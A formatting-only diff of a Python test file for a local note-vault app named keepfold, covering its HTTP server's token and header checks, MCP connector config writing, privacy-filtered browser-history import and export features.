@@ -24,10 +24,10 @@ from keepfold import clients, update
 from keepfold.app import actions, server, status, targets, wizard
 
 pytestmark = pytest.mark.usefixtures("home")
-ENTRY = {"command": "C:\\tools\\keepfold.exe", "args": ["mcp", "--vault", "C:\\notes \"v\""]}
+ENTRY = {"command": "C:\\tools\\keepfold.exe", "args": ["mcp", "--vault", 'C:\\notes "v"']}
 REAL_KEPT = status.kept  # before conftest's fixture makes every probe fresh
 REAL_OBSIDIAN = server._obsidian  # before `fakes` replaces it
-MARKERS = (b"TITLEMARKER",b"URLMARKER", b"SEARCHMARKER", b"markerdomain", b"EXCERPTMARKER")
+MARKERS = (b"TITLEMARKER", b"URLMARKER", b"SEARCHMARKER", b"markerdomain", b"EXCERPTMARKER")
 
 
 def _free_port() -> int:
@@ -64,8 +64,11 @@ def fakes(monkeypatch):
     # the doctor's disk-encryption probe (Copy details runs the doctor) starts PowerShell, which
     # makes its own AppData folders in the temp home; `runner` binds fde.run at definition time
     real_fde = fde.status
-    monkeypatch.setattr(fde, "status", lambda path, **k: real_fde(
-        path, **{**k, "runner": lambda args, timeout=20: (1, "faked")}))
+    monkeypatch.setattr(
+        fde,
+        "status",
+        lambda path, **k: real_fde(path, **{**k, "runner": lambda args, timeout=20: (1, "faked")}),
+    )
     return calls
 
 
@@ -77,8 +80,7 @@ def vault(root_committed):
 
 def _serve(root):
     srv, app = server.make_server(root)
-    threading.Thread(target=srv.serve_forever, kwargs={"poll_interval": 0.05},
-                     daemon=True).start()
+    threading.Thread(target=srv.serve_forever, kwargs={"poll_interval": 0.05}, daemon=True).start()
     return srv, app
 
 
@@ -97,8 +99,9 @@ def unlocked(app):
     app.private_until = time.monotonic() + 3600
 
 
-def call(app, method, path, body=None, *, token=True, host=None, origin=None,
-         ctype="application/json"):
+def call(
+    app, method, path, body=None, *, token=True, host=None, origin=None, ctype="application/json"
+):
     c = http.client.HTTPConnection("127.0.0.1", app.port, timeout=30)
     headers = {"Host": host or f"127.0.0.1:{app.port}"}
     if token:
@@ -183,7 +186,7 @@ def test_home_is_the_live_dashboard(app):
     assert "default-src 'self'" in csp and "unsafe" not in csp
     assert r.getheader("Referrer-Policy") == "no-referrer"
     raw = call(app, "GET", "/?t=wrong", token=False)[2]
-    assert app.token.encode() not in raw and b"./dash.js?t=\"" in raw
+    assert app.token.encode() not in raw and b'./dash.js?t="' in raw
     assert call(app, "GET", "/api/home", token=False)[0] == 401
     assert call(app, "GET", "/api/home/version", token="wrong")[0] == 401
     assert call(app, "GET", "/api/home/version")[0] == 200
@@ -214,7 +217,9 @@ def test_start_tries_the_fixed_port_first(vault, monkeypatch):
             monkeypatch.setattr(server, "PORT", port)
             srv, a, url = server.start(vault, echo=lambda *x: None)
             try:
-                assert (a.port == port) is not busy and url.startswith(f"http://127.0.0.1:{a.port}/")
+                assert (a.port == port) is not busy and url.startswith(
+                    f"http://127.0.0.1:{a.port}/"
+                )
             finally:
                 server.finish(srv, a)
     finally:
@@ -246,14 +251,21 @@ def test_get_never_changes_anything(app, vault, home, fakes):
     before = snapshot(home, vault)
     for path in [*app.get, *app.post]:  # a site or passage with none named: not found
         code = call(app, "GET", path)[0]
-        assert code in ((404,) if path in ("/api/home/site", "/api/chat/passage")
-                        else (200, 405)), path
+        assert code in (
+            (404,) if path in ("/api/home/site", "/api/chat/passage") else (200, 405)
+        ), path
     after = snapshot(home, vault)
     # /api/home lays the brain out once and keeps it there, and stores the blob it drew and
     # its build's memo for the next start: view caches, as the dashboard's
     # and the search index (R71), a cache: index.db, its -wal and -shm
-    for name in ("brain-layout.json", "brain-blob.json", "brain-memo.json", "index.db",
-                 "index.db-wal", "index.db-shm"):
+    for name in (
+        "brain-layout.json",
+        "brain-blob.json",
+        "brain-memo.json",
+        "index.db",
+        "index.db-wal",
+        "index.db-shm",
+    ):
         after.pop(str(vault / ".keepfold" / name), None)
     assert after == before
     assert app.jobs.cur is None and not app.stop.is_set()
@@ -295,6 +307,7 @@ def test_status_keeps_its_slow_probes_and_asks_again_after_an_action(app, monkey
             hold.wait(10)
             finished.append(1)
         return ["qwen3:1.7b"]
+
     monkeypatch.setattr(status, "ollama_models", slow_ollama)
     first = call(app, "GET", "/api/status")[1]
     assert asked == ["ollama"]
@@ -400,12 +413,17 @@ def test_the_welcome_guide_is_done_once_and_keeps_the_other_app_keys(app):
     assert call(app, "GET", "/api/setup")[1]["welcome_done"] is False
     # the page's quick look at boot: no probes, just the flag and whether a vault is set up
     assert call(app, "GET", "/api/app/welcome")[1] == {"welcome_done": False, "vault": True}
-    for bad in ({"welcome_done": False}, {"welcome_done": "yes"}, {},
-                {"welcome_done": True, "other": 2}):
+    for bad in (
+        {"welcome_done": False},
+        {"welcome_done": "yes"},
+        {},
+        {"welcome_done": True, "other": 2},
+    ):
         assert call(app, "POST", "/api/app/welcome", bad)[0] == 400, bad
     assert taint.config()["app"] == {"other": 1, "first_run_hidden": True}
     assert call(app, "POST", "/api/app/welcome", {"welcome_done": True})[1] == {
-        "welcome_done": True}
+        "welcome_done": True
+    }
     assert taint.config()["app"] == {"other": 1, "first_run_hidden": True, "welcome_done": True}
     assert call(app, "GET", "/api/setup")[1]["welcome_done"] is True
     assert call(app, "GET", "/api/app/welcome")[1]["welcome_done"] is True
@@ -437,15 +455,21 @@ def test_first_run_without_a_vault():
 def daytime(monkeypatch):
     """Noon for start_url: by night the link is /manage?t=…#tonight (test_tonight covers it)."""
     import functools
-    monkeypatch.setattr(server, "start_url", functools.partial(
-        server.start_url, now=datetime(2026, 11, 20, 12)))
+
+    monkeypatch.setattr(
+        server, "start_url", functools.partial(server.start_url, now=datetime(2026, 11, 20, 12))
+    )
 
 
 def test_run_prints_the_link_and_quits(vault, monkeypatch):
     daytime(monkeypatch)
     lines: list[str] = []
-    t = threading.Thread(target=server.run, args=(vault,),
-                         kwargs={"open_browser": False, "echo": lines.append}, daemon=True)
+    t = threading.Thread(
+        target=server.run,
+        args=(vault,),
+        kwargs={"open_browser": False, "echo": lines.append},
+        daemon=True,
+    )
     t.start()
     for _ in range(100):
         if lines:
@@ -454,9 +478,16 @@ def test_run_prints_the_link_and_quits(vault, monkeypatch):
     url = lines[0].split(": ", 1)[1]
     port, token = int(url.split(":")[2].split("/")[0]), url.split("?t=")[1]
     c = http.client.HTTPConnection("127.0.0.1", port, timeout=10)
-    c.request("POST", "/api/quit", body=b"{}", headers={
-        "Host": f"127.0.0.1:{port}", "X-Keepfold-Token": token,
-        "Content-Type": "application/json"})
+    c.request(
+        "POST",
+        "/api/quit",
+        body=b"{}",
+        headers={
+            "Host": f"127.0.0.1:{port}",
+            "X-Keepfold-Token": token,
+            "Content-Type": "application/json",
+        },
+    )
     assert c.getresponse().status == 200
     t.join(15)
     assert not t.is_alive()
@@ -465,9 +496,14 @@ def test_run_prints_the_link_and_quits(vault, monkeypatch):
 # ---- connectors on temp homes --------------------------------------------------------------
 
 
-JSON_TARGETS = {"antigravity": ".gemini/config/mcp_config.json", "cursor": ".cursor/mcp.json",
-                "windsurf": ".codeium/windsurf/mcp_config.json", "lmstudio": ".lmstudio/mcp.json",
-                "gemini-cli": ".gemini/settings.json", "vscode": None}
+JSON_TARGETS = {
+    "antigravity": ".gemini/config/mcp_config.json",
+    "cursor": ".cursor/mcp.json",
+    "windsurf": ".codeium/windsurf/mcp_config.json",
+    "lmstudio": ".lmstudio/mcp.json",
+    "gemini-cli": ".gemini/settings.json",
+    "vscode": None,
+}
 
 
 def _baks(p: Path) -> list[Path]:
@@ -523,8 +559,9 @@ def test_antigravity_moves_to_its_2_0_config_file(home):
         assert "keepfold" not in json.loads(p.read_text(encoding="utf-8"))["mcpServers"]
 
 
-@pytest.mark.parametrize("bad", ["{not json", "[1, 2]", '{"mcpServers": []}',
-                                 '{\n  // a comment\n  "mcpServers": {}\n}'])
+@pytest.mark.parametrize(
+    "bad", ["{not json", "[1, 2]", '{"mcpServers": []}', '{\n  // a comment\n  "mcpServers": {}\n}']
+)
 def test_bad_json_is_refused_and_untouched(home, bad):
     path = home / ".cursor" / "mcp.json"
     path.parent.mkdir(parents=True)
@@ -546,8 +583,11 @@ def test_new_file_gets_no_backup(home):
 
 
 def test_claude_desktop_uses_its_config_folder(home):
-    folder = home / {"win32": "APPDATA", "darwin": "Library/Application Support"}.get(
-        sys.platform, ".config") / "Claude"  # clients.claude_desktop_config_paths
+    folder = (
+        home
+        / {"win32": "APPDATA", "darwin": "Library/Application Support"}.get(sys.platform, ".config")
+        / "Claude"
+    )  # clients.claude_desktop_config_paths
     t = targets.by_id()["claude-desktop"]
     if not str(folder).startswith(str(home)):
         pytest.skip("APPDATA is not under the temp home")
@@ -568,8 +608,10 @@ def test_gemini_block_between_markers(home):
     md = home / ".gemini" / "GEMINI.md"
     md.write_text("# Mine\n\nKeep this.\n", encoding="utf-8")
     t = targets.by_id()["gemini-cli"]
-    assert {r["file"] for r in t.plan(True, ENTRY)} == {str(home / ".gemini" / "settings.json"),
-                                                        str(md)}
+    assert {r["file"] for r in t.plan(True, ENTRY)} == {
+        str(home / ".gemini" / "settings.json"),
+        str(md),
+    }
     t.apply(ENTRY)
     t.apply(ENTRY)  # idempotent: one block
     text = md.read_text(encoding="utf-8")
@@ -626,27 +668,34 @@ def test_codex_refuses_bad_or_inline_toml(home):
 def test_codex_sub_table_of_keepfold_goes_too(home):
     p = home / ".codex" / "config.toml"
     p.parent.mkdir()
-    p.write_text('[mcp_servers.keepfold]\ncommand = "old"\n\n[mcp_servers.keepfold.env]\nA = "1"\n'
-                 '\n[tui]\nx = 1\n', encoding="utf-8")
+    p.write_text(
+        '[mcp_servers.keepfold]\ncommand = "old"\n\n[mcp_servers.keepfold.env]\nA = "1"\n'
+        "\n[tui]\nx = 1\n",
+        encoding="utf-8",
+    )
     targets.by_id()["codex"].apply(ENTRY)
     data = tomllib.loads(p.read_text(encoding="utf-8"))
     assert data["mcp_servers"]["keepfold"] == ENTRY and data["tui"] == {"x": 1}
 
 
 def test_claude_code_plugin_via_cli(home, monkeypatch, fakes):
-    monkeypatch.setattr(targets, "_which", lambda c: "C:\\bin\\claude.exe" if c == "claude"
-                        else None)
-    monkeypatch.setattr(targets, "_run", lambda args, timeout=300: (fakes.append(args),
-                                                                     (True, "ok"))[1])
+    monkeypatch.setattr(
+        targets, "_which", lambda c: "C:\\bin\\claude.exe" if c == "claude" else None
+    )
+    monkeypatch.setattr(
+        targets, "_run", lambda args, timeout=300: (fakes.append(args), (True, "ok"))[1]
+    )
     t = targets.by_id()["claude-code"]
     assert t.detect() and not t.connected()
     plan = t.plan(True, ENTRY)
     assert len(plan) == 1 and "claude plugin install keepfold@keepfold" in plan[0]["detail"]
     t.apply(ENTRY)
     from keepfold import cli
-    assert fakes[-2:] == [["C:\\bin\\claude.exe", "plugin", "marketplace", "add",
-                           str(cli._marketplace())],
-                          ["C:\\bin\\claude.exe", "plugin", "install", "keepfold@keepfold"]]
+
+    assert fakes[-2:] == [
+        ["C:\\bin\\claude.exe", "plugin", "marketplace", "add", str(cli._marketplace())],
+        ["C:\\bin\\claude.exe", "plugin", "install", "keepfold@keepfold"],
+    ]
     s = home / ".claude" / "settings.json"
     s.parent.mkdir()
     s.write_text('{"enabledPlugins": {"keepfold@keepfold": true}}', encoding="utf-8")
@@ -670,6 +719,7 @@ def test_claude_code_without_cli_edits_claude_json(home):
 
 def test_connect_copies_the_five_text_under_five(app, home):
     from keepfold import packs  # TOOLS5: Copy instructions follows `mcp.tools`
+
     (home / ".keepfold").mkdir(exist_ok=True)
     (home / ".keepfold" / "config.yaml").write_text("mcp: {tools: five}\n", encoding="utf-8")
     assert call(app, "GET", "/api/connect")[1]["instructions"] == packs.USE_TEXT_FIVE
@@ -681,14 +731,19 @@ def test_connect_over_the_api(app, home, vault):
     rows = {r["id"]: r for r in js["targets"]}
     assert len(rows) == 14 and rows["cursor"]["detected"] and not rows["windsurf"]["detected"]
     from keepfold import packs  # CN: Copy instructions copies this, on rows saying where
+
     assert js["instructions"] == packs.USE_TEXT and rows["cursor"]["paste"] == targets.PASTE_CURSOR
-    assert str(vault.resolve()) in json.loads(rows["cursor"]["snippet"])[
-        "mcpServers"]["keepfold"]["args"]
+    assert (
+        str(vault.resolve())
+        in json.loads(rows["cursor"]["snippet"])["mcpServers"]["keepfold"]["args"]
+    )
     want = {"cursor": True, "windsurf": True}
     _, plan, _, _ = call(app, "POST", "/api/connect/plan", {"want": want})
     rule = home / ".cursor" / "rules" / "keepfold.mdc"
     assert [(r["id"], r["change"], r["file"]) for r in plan["rows"]] == [  # windsurf: not found
-        ("cursor", "add", str(home / ".cursor" / "mcp.json")), ("cursor", "add", str(rule))]
+        ("cursor", "add", str(home / ".cursor" / "mcp.json")),
+        ("cursor", "add", str(rule)),
+    ]
     assert not (home / ".cursor" / "mcp.json").exists()
     assert call(app, "POST", "/api/connect/apply", {"want": want})[0] == 200
     job = wait_job(app)
@@ -711,16 +766,28 @@ def _browsing(home: Path, vault: Path) -> None:
     from keepfold.browse.selftest import _chromium
 
     now = datetime.now(UTC) - timedelta(days=1)
-    _chromium(home / "LOCALAPPDATA" / "Google" / "Chrome" / "User Data" / "Default" / "History",
-              [(now, "https://markerdomain.example/URLMARKER", "Chess TITLEMARKER"),
-               (now + timedelta(minutes=5), "https://www.google.com/search?q=SEARCHMARKER",
-                "SEARCHMARKER - Google"),
-               (now + timedelta(minutes=9), "https://example.org/a", "Algebra TITLEMARKER")])
+    _chromium(
+        home / "LOCALAPPDATA" / "Google" / "Chrome" / "User Data" / "Default" / "History",
+        [
+            (now, "https://markerdomain.example/URLMARKER", "Chess TITLEMARKER"),
+            (
+                now + timedelta(minutes=5),
+                "https://www.google.com/search?q=SEARCHMARKER",
+                "SEARCHMARKER - Google",
+            ),
+            (now + timedelta(minutes=9), "https://example.org/a", "Algebra TITLEMARKER"),
+        ],
+    )
     d = vault / ".keepfold" / "browse"
     d.mkdir(parents=True)
-    rec = {"url": "https://markerdomain.example/x?URLMARKER=1", "title": "Read TITLEMARKER",
-           "start": now.strftime("%Y-%m-%dT%H:%M:%S.000Z"), "active_ms": 60000,
-           "excerpt": "EXCERPTMARKER text", "kind": "page"}
+    rec = {
+        "url": "https://markerdomain.example/x?URLMARKER=1",
+        "title": "Read TITLEMARKER",
+        "start": now.strftime("%Y-%m-%dT%H:%M:%S.000Z"),
+        "active_ms": 60000,
+        "excerpt": "EXCERPTMARKER text",
+        "kind": "page",
+    }
     (d / f"inbox-{now:%Y-%m-%d}.jsonl").write_text(json.dumps(rec) + "\n", encoding="utf-8")
 
 
@@ -752,26 +819,49 @@ def test_browsing_answers_hold_counts_only(app, home, vault, monkeypatch):
 def test_past_history_scan_then_import_mocked(app, home, monkeypatch):
     from keepfold.browse import build, sources
 
-    found = [sources.Source("chrome", "Default", home / "a"),
-             sources.Source("comet", "Default", home / "b")]
+    found = [
+        sources.Source("chrome", "Default", home / "a"),
+        sources.Source("comet", "Default", home / "b"),
+    ]
     monkeypatch.setattr(sources, "discover", lambda *a, **k: found)
-    monkeypatch.setattr(sources, "scan", lambda srcs, settings, tz=None: [
-        {"source": "chrome/Default", "visits": 12, "searches": 2, "first": "2021-01-02",
-         "last": "2026-11-16", "dropped": 1, "private": 3, "kept": 8, "maybe": 0},
-        {"source": "comet/Default", "error": "OSError", "why": "locked TITLEMARKER"}])
+    monkeypatch.setattr(
+        sources,
+        "scan",
+        lambda srcs, settings, tz=None: [
+            {
+                "source": "chrome/Default",
+                "visits": 12,
+                "searches": 2,
+                "first": "2021-01-02",
+                "last": "2026-11-16",
+                "dropped": 1,
+                "private": 3,
+                "kept": 8,
+                "maybe": 0,
+            },
+            {"source": "comet/Default", "error": "OSError", "why": "locked TITLEMARKER"},
+        ],
+    )
     runs = []
 
-    def fake_run(v, srcs, settings, *, embed=None, runner=None, budget=None, progress=None,
-                 **kw):
+    def fake_run(v, srcs, settings, *, embed=None, runner=None, budget=None, progress=None, **kw):
         runs.append(([s.key for s in srcs], kw))
         for s in srcs:
             progress(s.key, 12, 12, None)
-        return {"sources": len(srcs), "kept": 8, "private": 3, "dropped": 1,
-                "private_written": 5, "public_written": 0, "days_from": "2020-12-28",
-                "visible_to_claude": False}
+        return {
+            "sources": len(srcs),
+            "kept": 8,
+            "private": 3,
+            "dropped": 1,
+            "private_written": 5,
+            "public_written": 0,
+            "days_from": "2020-12-28",
+            "visible_to_claude": False,
+        }
 
     monkeypatch.setattr(build, "run", fake_run)
     from keepfold import semantic
+
     call(app, "POST", "/api/browse/import", {"sources": ["chrome/Default"]})
     job = wait_job(app)  # no search model: it stops first and offers the download
     assert job["result"]["need"] == "embed" and "search model first" in job["result"]["lines"][0]
@@ -790,10 +880,15 @@ def test_past_history_scan_then_import_mocked(app, home, monkeypatch):
     call(app, "POST", "/api/browse/import", {"sources": ["chrome/Default"]})
     job = wait_job(app, seen)
     assert [(k, {x: kw[x] for x in kw if x != "step"}) for k, kw in runs] == [
-        (["chrome/Default"], {"takeout": None, "summaries": False})]  # no `since`: all of it
+        (["chrome/Default"], {"takeout": None, "summaries": False})
+    ]  # no `since`: all of it
     c = job["result"]["counts"]
-    assert (c["days_written"], c["private_pages"], c["dropped"], c["local_model_used"]) == \
-        (5, 5, 1, False)
+    assert (c["days_written"], c["private_pages"], c["dropped"], c["local_model_used"]) == (
+        5,
+        5,
+        1,
+        False,
+    )
     assert b"TITLEMARKER" not in raw + b"".join(seen)
     assert call(app, "POST", "/api/browse/import", {"sources": []})[0] == 400
 
@@ -815,9 +910,17 @@ def test_past_history_scan_then_import_mocked(app, home, monkeypatch):
 
 
 def test_safe_keeps_numbers_and_dates_only():
-    got = status.safe({"n": 3, "ok": True, "day": "2026-11-17", "t": "2026-11-17T10:00:00Z",
-                       "title": "Chess TITLEMARKER", "url": "https://x.example/2026-11-17",
-                       "nested": {"a": 1}})
+    got = status.safe(
+        {
+            "n": 3,
+            "ok": True,
+            "day": "2026-11-17",
+            "t": "2026-11-17T10:00:00Z",
+            "title": "Chess TITLEMARKER",
+            "url": "https://x.example/2026-11-17",
+            "nested": {"a": 1},
+        }
+    )
     assert got == {"n": 3, "ok": True, "day": "2026-11-17", "t": "2026-11-17T10:00:00Z"}
 
 
@@ -827,13 +930,24 @@ def test_the_live_import_reads_new_history_quietly(app, vault, home, monkeypatch
     the browse lock is held, not without the search model. Whatever the last import's age."""
     from keepfold import semantic
     from keepfold.browse import build, sites, sources
-    monkeypatch.setattr(sources, "discover", lambda *a, **k: [
-        sources.Source("chrome", "Default", home / "a"),
-        sources.Source("comet", "Default", home / "b")])
+
+    monkeypatch.setattr(
+        sources,
+        "discover",
+        lambda *a, **k: [
+            sources.Source("chrome", "Default", home / "a"),
+            sources.Source("comet", "Default", home / "b"),
+        ],
+    )
     monkeypatch.setattr(semantic, "load_embedder", lambda *a, **k: lambda texts: None)
     runs = []
-    monkeypatch.setattr(build, "run", lambda v, srcs, settings, **kw: runs.append(
-        sorted(s.key for s in srcs)) or {"sources": len(srcs)})
+    monkeypatch.setattr(
+        build,
+        "run",
+        lambda v, srcs, settings, **kw: (
+            runs.append(sorted(s.key for s in srcs)) or {"sources": len(srcs)}
+        ),
+    )
     cfg = home / ".keepfold" / "config.yaml"
     cfg.parent.mkdir(exist_ok=True)
     cfg.write_text("browse: {}\n", encoding="utf-8")  # no browsers filter: every one found
@@ -844,8 +958,9 @@ def test_the_live_import_reads_new_history_quietly(app, vault, home, monkeypatch
     state.write_text(json.dumps({"last_run": old}), encoding="utf-8")
     assert app.auto_import() is None  # no browser imported before: none is read unasked
     # the user ticked only comet in the import dialog: chrome stays unread though found
-    state.write_text(json.dumps({"last_run": old, "sources": {"comet/Default": {"cursor": 1}}}),
-                     encoding="utf-8")
+    state.write_text(
+        json.dumps({"last_run": old, "sources": {"comet/Default": {"cursor": 1}}}), encoding="utf-8"
+    )
     gate = threading.Event()
     app.jobs.start("Something else", "vault", lambda job: gate.wait(5))
     assert app.auto_import() is None  # another job runs
@@ -857,54 +972,90 @@ def test_the_live_import_reads_new_history_quietly(app, vault, home, monkeypatch
     assert app.auto_import() is None
     cfg.write_text("browse: {}\n", encoding="utf-8")
     from keepfold.app import status
+
     real = status.embedding
     monkeypatch.setattr(status, "embedding", lambda: {**real(), "downloaded": False})
     assert app.auto_import() is None  # no search model: the job would only stop at once
     monkeypatch.setattr(status, "embedding", lambda: {**real(), "downloaded": True})
-    state.write_text(json.dumps({"last_run": datetime.now(UTC).strftime("%Y-%m-%dT%H:%M:%SZ"),
-                                 "sources": {"comet/Default": {"cursor": 1}}}), encoding="utf-8")
+    state.write_text(
+        json.dumps(
+            {
+                "last_run": datetime.now(UTC).strftime("%Y-%m-%dT%H:%M:%SZ"),
+                "sources": {"comet/Default": {"cursor": 1}},
+            }
+        ),
+        encoding="utf-8",
+    )
     got = app.auto_import()  # a minute-old import: live all the same, and no job of its own
     assert got["live"]["sources"] == 1 and runs == [["comet/Default"]]
     assert app.jobs.cur.name == "Something else"
 
 
-def test_an_untick_at_import_keeps_the_profile_out_of_automatic_imports(app, vault, home,
-                                                                        monkeypatch):
+def test_an_untick_at_import_keeps_the_profile_out_of_automatic_imports(
+    app, vault, home, monkeypatch
+):
     """The import request's unticked keys go to browse.skip_profiles (other browse keys kept),
     the history list sends them as skip, auto_sources leaves them out; ticking again clears."""
     from keepfold import browse_serve
     from keepfold.browse import build, sources
     from keepfold.vault import Vault
-    monkeypatch.setattr(sources, "discover", lambda *a, **k: [
-        sources.Source("chrome", "Default", home / "a"),
-        sources.Source("comet", "Default", home / "b")])
+
+    monkeypatch.setattr(
+        sources,
+        "discover",
+        lambda *a, **k: [
+            sources.Source("chrome", "Default", home / "a"),
+            sources.Source("comet", "Default", home / "b"),
+        ],
+    )
     cfg = home / ".keepfold" / "config.yaml"
     cfg.parent.mkdir(exist_ok=True)
     cfg.write_text("browse:\n  auto_import_hours: 3\n", encoding="utf-8")
     state = vault / build.STATE
     state.parent.mkdir(parents=True, exist_ok=True)
-    state.write_text(json.dumps({"sources": {"chrome/Default": {"cursor": 1},
-                                             "comet/Default": {"cursor": 1}}}), encoding="utf-8")
-    assert call(app, "POST", "/api/browse/import",
-                {"sources": ["comet/Default"], "skip": "chrome/Default"})[0] == 400
-    call(app, "POST", "/api/browse/import", {"sources": ["comet/Default"],
-                                             "skip": ["chrome/Default"]})
+    state.write_text(
+        json.dumps({"sources": {"chrome/Default": {"cursor": 1}, "comet/Default": {"cursor": 1}}}),
+        encoding="utf-8",
+    )
+    assert (
+        call(
+            app,
+            "POST",
+            "/api/browse/import",
+            {"sources": ["comet/Default"], "skip": "chrome/Default"},
+        )[0]
+        == 400
+    )
+    call(
+        app,
+        "POST",
+        "/api/browse/import",
+        {"sources": ["comet/Default"], "skip": ["chrome/Default"]},
+    )
     wait_job(app)  # no search model: the job stops first; the choice is saved all the same
     b = status.config()["browse"]
     assert b == {"auto_import_hours": 3, "skip_profiles": ["chrome/Default"]}
     _, got, _, _ = call(app, "GET", "/api/browse")
-    assert [(s["key"], s["skip"]) for s in got["history"]["sources"]] == \
-        [("chrome/Default", True), ("comet/Default", False)]
+    assert [(s["key"], s["skip"]) for s in got["history"]["sources"]] == [
+        ("chrome/Default", True),
+        ("comet/Default", False),
+    ]
     assert [s.key for s in browse_serve.auto_sources(Vault(vault))] == ["comet/Default"]
     call(app, "POST", "/api/browse/import", {"sources": ["comet/Default"], "from": "browse"})
     wait_job(app)  # Status's button sends no skip: the saved unticks stay
     assert status.config()["browse"]["skip_profiles"] == ["chrome/Default"]
-    call(app, "POST", "/api/browse/import", {"sources": ["chrome/Default", "comet/Default"],
-                                             "skip": []})
+    call(
+        app,
+        "POST",
+        "/api/browse/import",
+        {"sources": ["chrome/Default", "comet/Default"], "skip": []},
+    )
     wait_job(app)
     assert status.config()["browse"]["skip_profiles"] == []
-    assert [s.key for s in browse_serve.auto_sources(Vault(vault))] == \
-        ["chrome/Default", "comet/Default"]
+    assert [s.key for s in browse_serve.auto_sources(Vault(vault))] == [
+        "chrome/Default",
+        "comet/Default",
+    ]
 
 
 def test_process_now_reads_only_the_automatic_imports_profiles(vault, home, monkeypatch):
@@ -912,24 +1063,33 @@ def test_process_now_reads_only_the_automatic_imports_profiles(vault, home, monk
     before, never one unticked or never ticked."""
     from keepfold import browse_serve
     from keepfold.browse import build, sources
-    monkeypatch.setattr(sources, "discover", lambda *a, **k: [
-        sources.Source(b, "Default", home / b) for b in ("chrome", "comet", "edge")])
+
+    monkeypatch.setattr(
+        sources,
+        "discover",
+        lambda *a, **k: [
+            sources.Source(b, "Default", home / b) for b in ("chrome", "comet", "edge")
+        ],
+    )
     cfg = home / ".keepfold" / "config.yaml"
     cfg.parent.mkdir(exist_ok=True)
     cfg.write_text("browse:\n  skip_profiles: [comet/Default]\n", encoding="utf-8")
     state = vault / build.STATE
     state.parent.mkdir(parents=True, exist_ok=True)
-    state.write_text(json.dumps({"sources": {"chrome/Default": {}, "comet/Default": {}}}),
-                     encoding="utf-8")
+    state.write_text(
+        json.dumps({"sources": {"chrome/Default": {}, "comet/Default": {}}}), encoding="utf-8"
+    )
     got = []
-    monkeypatch.setattr(browse_serve, "run_import", lambda v, srcs=None: got.append(
-        [s.key for s in srcs]) or {})
+    monkeypatch.setattr(
+        browse_serve, "run_import", lambda v, srcs=None: got.append([s.key for s in srcs]) or {}
+    )
     actions.browse_process(server.Job("p", "browse", False), vault)
     assert got == [["chrome/Default"]]
 
 
 def _vault(root):
     from keepfold.vault import Vault
+
     return Vault(root)
 
 
@@ -937,6 +1097,7 @@ def test_auto_import_setting_saved_and_checked(app, home):
     assert call(app, "GET", "/api/browse")[1]["settings"]["auto_import_hours"] == 6
     assert call(app, "POST", "/api/browse/auto", {"hours": 12})[0] == 200
     from keepfold import taint
+
     assert taint.config()["browse"]["auto_import_hours"] == 12
     assert call(app, "GET", "/api/browse")[1]["settings"]["auto_import_hours"] == 12
     assert call(app, "POST", "/api/browse/auto", {"hours": 0})[0] == 200
@@ -955,10 +1116,17 @@ def test_the_extension_routes_are_gone(app, vault):
 
 
 def test_browse_settings_saved_and_checked(app, home):
-    body = {"visible_to_claude": False, "adult": "private", "sensitive": "private",
-            "deny": "a.example\nB.example", "allow": [], "private": ["c.example"]}
+    body = {
+        "visible_to_claude": False,
+        "adult": "private",
+        "sensitive": "private",
+        "deny": "a.example\nB.example",
+        "allow": [],
+        "private": ["c.example"],
+    }
     assert call(app, "POST", "/api/browse/settings", body)[0] == 200
     from keepfold import taint
+
     b = taint.config()["browse"]
     assert b["deny_domains"] == ["a.example", "b.example"] and b["adult"] == "private"
     assert call(app, "POST", "/api/browse/settings", {**body, "adult": "x"})[0] == 400
@@ -968,6 +1136,7 @@ def test_browse_settings_saved_and_checked(app, home):
 
 def test_privacy_switch_saves_only_hide_ids(app, home):
     from keepfold import taint
+
     assert call(app, "GET", "/api/connect")[1]["hide_ids"] is True  # on unless saved off
     taint.write_config({"privacy": {"hide_id_types": ["pan"]}, "browse": {"adult": "skip"}})
     assert call(app, "POST", "/api/privacy", {"hide_ids": "no"})[0] == 400
@@ -996,12 +1165,18 @@ def test_vault_actions(app, unlocked, vault, fakes):
 
 
 def test_export_snapshot_downloads_in_the_browser_and_saves_by_dialog_in_the_window(
-        app, vault, monkeypatch, tmp_path):
+    app, vault, monkeypatch, tmp_path
+):
     from types import SimpleNamespace
 
     from conftest import note
-    note(vault, "notes/private-thoughts.md",
-         'id: "private-thoughts"\ntitle: "PRIVMARKER"\nprivate: true\n', "PRIVMARKER diary")
+
+    note(
+        vault,
+        "notes/private-thoughts.md",
+        'id: "private-thoughts"\ntitle: "PRIVMARKER"\nprivate: true\n',
+        "PRIVMARKER diary",
+    )
     assert call(app, "POST", "/api/vault/export", {})[1] == {"download": "/api/vault/snapshot"}
     code, _, raw, r = call(app, "GET", "/api/vault/snapshot")
     assert code == 200 and r.getheader("Content-Type").startswith("text/html")
@@ -1017,6 +1192,7 @@ def test_export_snapshot_downloads_in_the_browser_and_saves_by_dialog_in_the_win
     def dialog(kind, **kw):
         asked.append((kind, kw["save_filename"]))
         return str(dest) if len(asked) == 1 else None
+
     app.desktop = SimpleNamespace(win=SimpleNamespace(create_file_dialog=dialog))
     assert call(app, "POST", "/api/vault/export", {})[1]["job"] == "Exporting a snapshot"
     assert wait_job(app)["result"] == {"ok": True, "path": str(dest)}
@@ -1026,33 +1202,41 @@ def test_export_snapshot_downloads_in_the_browser_and_saves_by_dialog_in_the_win
 
 
 def test_save_picture_downloads_in_the_browser_and_saves_by_dialog_in_the_window(
-        app, vault, monkeypatch, tmp_path):
+    app, vault, monkeypatch, tmp_path
+):
     """POST /api/brain/picture: the browser app downloads the PNG itself; the desktop window
     asks where (Downloads first, keepfold-brain-<day>.png) and writes only there; a bad payload,
     a non-PNG and one over 8 MB are refused with one sentence; no key, no picture."""
     import base64
     from types import SimpleNamespace
+
     png = b"\x89PNG\r\n\x1a\n" + b"\x00" * 64
     body = {"png": base64.b64encode(png).decode(), "day": "2026-11-24"}
     before = snapshot(vault)
     assert call(app, "POST", "/api/brain/picture", body)[:2] == (200, {"download": True})
     refused = (400, {"error": "That picture could not be saved."})
     over = b"\x89PNG\r\n\x1a\n" + b"\x00" * server.PICTURE_MAX
-    for bad in ({}, {"png": 5}, {"png": "not base64!"},
-                {"png": base64.b64encode(b"GIF89a").decode()},
-                {"png": base64.b64encode(over).decode()}):
+    for bad in (
+        {},
+        {"png": 5},
+        {"png": "not base64!"},
+        {"png": base64.b64encode(b"GIF89a").decode()},
+        {"png": base64.b64encode(over).decode()},
+    ):
         assert call(app, "POST", "/api/brain/picture", bad)[:2] == refused, list(bad)
     assert call(app, "POST", "/api/brain/picture", body, token=False)[0] == 401
